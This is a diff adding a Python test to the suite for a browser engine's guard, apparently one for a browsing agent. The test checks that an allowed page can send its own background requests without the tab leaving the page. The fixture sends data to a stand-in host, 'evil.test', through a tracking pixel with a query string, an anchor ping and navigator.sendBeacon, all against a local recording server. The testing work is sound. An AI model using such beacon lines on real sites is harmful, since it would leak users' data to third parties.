@@ -1,6 +1,7 @@
 """P4e E2: the browser engine's guard, offline, against a fake site that records what it receives."""
 from __future__ import annotations
 
+import asyncio
 import os
 import threading
 import time
@@ -204,3 +205,27 @@ def test_a_short_code_is_hidden_without_mangling_the_page(engine, sites):
     pin_line = next(line for line in snapshot.splitlines() if 'textbox "PIN"' in line)
     assert pin_line.rstrip().endswith(": (hidden)")
     assert '"3"' in snapshot or ": 3" in snapshot  # an ordinary field keeps its value
+
+
+def test_a_granted_sites_own_background_requests_are_its_own_business(engine, sites):
+    """The chosen policy (P4e review, P2 re-rated): the guard stops Atlas's tab from *going* to a site you
+    haven't allowed. A page you allowed may still make its own requests elsewhere (scripts, images, beacons,
+    pings, prefetch): blocking them would break real sites, and they carry nothing that site doesn't already have.
+    The page stays where it is."""
+    engine.visit(sites.url("supplier.test", "/bill"))
+    port = sites.port
+
+    async def page_scripts():
+        await engine._page.set_content(f"""
+          <img src="http://evil.test:{port}/pixel.gif?d=page">
+          <a id=ping href="#" ping="http://evil.test:{port}/ping">ping</a>
+          <script>navigator.sendBeacon('http://evil.test:{port}/beacon', 'page')</script>""")
+        await engine._page.click("#ping")
+        await asyncio.sleep(1.0)
+        return engine._page.url
+
+    sites.received.clear()
+    stayed = engine._call(page_scripts)
+    assert "supplier.test" in stayed            # no navigation away
+    paths = {path.split("?")[0] for host, _, path in sites.got("evil.test")}
+    assert "/pixel.gif" in paths and "/beacon" in paths  # the site's own requests went out, by design
